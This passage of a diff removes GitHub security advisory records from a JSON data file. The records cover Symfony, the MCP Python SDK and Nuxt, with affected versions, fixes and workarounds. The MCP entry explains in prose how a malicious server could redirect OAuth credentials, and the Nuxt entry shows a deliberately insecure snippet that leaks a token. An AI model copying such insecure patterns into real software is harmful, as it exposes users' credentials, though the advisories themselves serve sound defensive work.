-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/symfony",
-          "lt": "5.4.56",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/symfony",
-          "ge": "6.4.9",
-          "lt": "6.4.50",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/symfony",
-          "ge": "7.0.9",
-          "lt": "7.1.0",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/symfony",
-          "ge": "7.1.2",
-          "lt": "7.4.23",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/symfony",
-          "ge": "8.0.0",
-          "lt": "8.1.11",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-115563",
-      "ghsaId": "GHSA-qx49-fqc8-xw99",
-      "cve": "CVE-2026-115563",
-      "cwe": "CWE-345",
-      "sev": "high",
-      "summary": "Model Context Protocol Python SDK: OAuth client could send credentials to an authorization server chosen by the MCP server",
-      "description": "### Summary\nIn affected versions, the SDK's OAuth client support (`mcp.client.auth`) let the MCP server a client connected to decide where the client's OAuth credentials were sent:\n\n- the authorization server metadata `issuer` was not validated on every discovery path, and\n- stored or pre-provisioned client credentials were not bound to the authorization server they belong to.\n\nA malicious or compromised MCP server could therefore direct them to a token endpoint of its choosing:\n\n- by naming its own authorization server in its protected resource metadata, or\n- by publishing none and serving metadata that presents the user's real authorization server as the `issuer`.\n\nIt would then receive the `client_secret`, authorization code and PKCE `code_verifier` meant for that real server (or, with `PrivateKeyJWTOAuthProvider`, a signed client assertion).\n\n### Am I affected?\nYes, if both of these hold:\n\n- your application uses the SDK as an MCP client over HTTP with `OAuthClientProvider`, `ClientCredentialsOAuthProvider`, `PrivateKeyJWTOAuthProvider` or the deprecated 1.x `RFC7523OAuthClientProvider` as the transport's `auth` handler;\n- it may connect to an MCP server you do not fully trust while holding credentials for a legitimate authorization server (a pre-provisioned secret or signing key, or a stored client registration).\n\nAffected versions:\n\n- 1.9.1 through 1.29.1: no `issuer` check and no credential binding on any path.\n- 2.0.0 through 2.1.1: both missing whenever the server publishes no protected resource metadata (the legacy fallback) or answers `403 insufficient_scope`.\n- Both lines, on every path: `ClientCredentialsOAuthProvider` and `PrivateKeyJWTOAuthProvider` had no way to name the authorization server their credentials belong to.\n\nNot affected:\n\n- MCP servers built with the SDK\n- stdio clients\n- clients that attach their own tokens or headers\n\nThe rating is scored for the unattended providers. With the interactive `OAuthClientProvider` a person has to start the sign-in; scored that way it is 6.5 (`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N`).\n\n### Fix\nUpgrade to `mcp` 2.2.0 (2.x) or 1.30.0 (1.x) or later.\n\nIf you use `ClientCredentialsOAuthProvider` or `PrivateKeyJWTOAuthProvider`, upgrading changes nothing until you also pass `issuer=` (for example `issuer=\"https://auth.example.com\"`):\n\n- Without it they still follow whichever authorization server the MCP server advertises.\n- Omitting it now emits a deprecation warning, and it becomes required in ",
-      "publishedAt": "2026-11-19T22:45:40Z",
-      "updatedAt": "2026-11-19T22:45:41Z",
-      "url": "https://github.com/advisories/GHSA-qx49-fqc8-xw99",
-      "references": [
-        "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-qx49-fqc8-xw99",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-115563",
-        "https://github.com/modelcontextprotocol/python-sdk/pull/3398",
-        "https://github.com/modelcontextprotocol/python-sdk/pull/3431",
-        "https://github.com/modelcontextprotocol/python-sdk/pull/3435",
-        "https://github.com/modelcontextprotocol/python-sdk/commit/3eed7ce0a6aba76e8d94c4cfb9b266f41935392c",
-        "https://github.com/modelcontextprotocol/python-sdk/commit/979208c1157661eac0151f90974a1f96528003fa",
-        "https://github.com/modelcontextprotocol/python-sdk/commit/d060b36e1d095ef6e93e07ba5d59bb69b2ad449a",
-        "https://github.com/modelcontextprotocol/python-sdk/releases/tag/v1.30.0",
-        "https://github.com/modelcontextprotocol/python-sdk/releases/tag/v2.2.0",
-        "https://github.com/advisories/GHSA-qx49-fqc8-xw99"
-      ],
-      "patchUrls": [
-        "https://github.com/modelcontextprotocol/python-sdk/pull/3398",
-        "https://github.com/modelcontextprotocol/python-sdk/pull/3431",
-        "https://github.com/modelcontextprotocol/python-sdk/pull/3435",
-        "https://github.com/modelcontextprotocol/python-sdk/commit/3eed7ce0a6aba76e8d94c4cfb9b266f41935392c",
-        "https://github.com/modelcontextprotocol/python-sdk/commit/979208c1157661eac0151f90974a1f96528003fa",
-        "https://github.com/modelcontextprotocol/python-sdk/commit/d060b36e1d095ef6e93e07ba5d59bb69b2ad449a"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "mcp",
-          "ge": "2.0.0a1",
-          "lt": "2.2.0",
-          "id": "CVE-2026-115563",
-          "ghsaId": "GHSA-qx49-fqc8-xw99",
-          "cve": "CVE-2026-115563",
-          "cwe": "CWE-345",
-          "sev": "high",
-          "note": "Model Context Protocol Python SDK: OAuth client could send credentials to an authorization server chosen by the MCP server"
-        },
-        {
-          "ecosystem": "pip",
-          "name": "mcp",
-          "ge": "1.9.1",
-          "lt": "1.30.0",
-          "id": "CVE-2026-115563",
-          "ghsaId": "GHSA-qx49-fqc8-xw99",
-          "cve": "CVE-2026-115563",
-          "cwe": "CWE-345",
-          "sev": "high",
-          "note": "Model Context Protocol Python SDK: OAuth client could send credentials to an authorization server chosen by the MCP server"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-128075",
-      "ghsaId": "GHSA-96x6-fvhx-49hg",
-      "cve": "CVE-2026-128075",
-      "cwe": "CWE-209",
-      "sev": "medium",
-      "summary": "Nuxt exposes the message and data of unhandled errors thrown during server rendering",
-      "description": "### Summary\n\nWhen a page, plugin or route middleware throws an error that is not an HTTP error, Nuxt wraps it with `createError` before rendering the error page. The wrapped error was treated as one the app raised deliberately, so in production its `message` and `data` were sent to the client in the error page payload (`__NUXT_DATA__`) and in JSON error responses. For a failed `$fetch`, that is the URL that was requested (including its query string) and the body of the upstream error response.\n\n### Impact\n\nAn application is affected if server-rendered code lets an error with sensitive details reach the error page, for example:\n\n```vue\n<script setup lang=\"ts\">\nconst route = useRoute()\n// the upstream error body, and the token in the URL, reach the client if this request fails\nawait $fetch(`http://users.internal/users/${route.params.id}?token=${useRuntimeConfig().usersToken}`)\n</script>\n```\n\nAnyone who can make the request fail (for example by requesting an id the upstream service rejects) receives `[GET] \"http://users.internal/users/1?token=...\": 502` and the upstream response body. This happens regardless of what a custom `error.vue` renders, because the details are part of the payload. With the default configuration, the HTTP status line is not affected.\n\nThe same applies to any other error thrown during server rendering, such as a database driver error whose message names an internal host.\n\nErrors created deliberately with `createError` (or `showError`) are not affected: their `message` and `data` are meant for the client. Errors returned by `useFetch` and `useAsyncData` are also unchanged, as they are part of the payload by design. Server routes (`server/api`) are not affected.\n\n### Patches\n\nFixed in `nuxt@4.6.4`. Nuxt now marks any thrown value that is not already an HTTP error as `unhandled`, so the error page and JSON responses receive its status and a generic message. As a result, the error page no longer shows the message of an error thrown with `throw new Error(...)` in production; throw a `createError` with what the client may see instead.\n\nNuxt 3 has reached end of life and will not receive a fix. Upgrade to Nuxt 4, or apply the workaround below.\n\n### Workarounds\n\nCatch errors from server-side requests and rethrow them with only the details the client may see:\n\n```ts\ntry {\n  await $fetch(url)\n} catch (error) {\n  throw createError({ statusCode: 502, statusMessage: 'Upstream request failed' })\n}\n```\n\nAlternatively, add a Nitro plugin that hides th",
-      "publishedAt": "2026-11-16T15:01:26Z",
-      "updatedAt": "2026-11-16T15:01:28Z",
-      "url": "https://github.com/advisories/GHSA-96x6-fvhx-49hg",
-      "references": [
-        "https://github.com/nuxt/nuxt/security/advisories/GHSA-96x6-fvhx-49hg",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-128075",
-        "https://github.com/nuxt/nuxt/commit/8c56b71e4d0377c5c047799078db09c6b3d4fde5",
-        "https://github.com/nuxt/nuxt/releases/tag/v4.6.4",
-        "https://github.com/advisories/GHSA-96x6-fvhx-49hg"
-      ],
-      "patchUrls": [
-        "https://github.com/nuxt/nuxt/commit/8c56b71e4d0377c5c047799078db09c6b3d4fde5"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "nuxt",
-          "ge": "4.0.0",
-          "lt": "4.6.4",
-          "id": "CVE-2026-128075",
-          "ghsaId": "GHSA-96x6-fvhx-49hg",
-          "cve": "CVE-2026-128075",
-          "cwe": "CWE-209",
-          "sev": "medium",
-          "note": "Nuxt exposes the message and data of unhandled errors thrown during server rendering"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "nuxt",
-          "ge": "3.0.0",
-          "lt": "4.0.0",
-          "id": "CVE-2026-128075",
-          "ghsaId": "GHSA-96x6-fvhx-49hg",
-          "cve": "CVE-2026-128075",
-          "cwe": "CWE-209",
-          "sev": "medium",
-          "note": "Nuxt exposes the message and data of unhandled errors thrown during server rendering"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
     }
   ]
 }
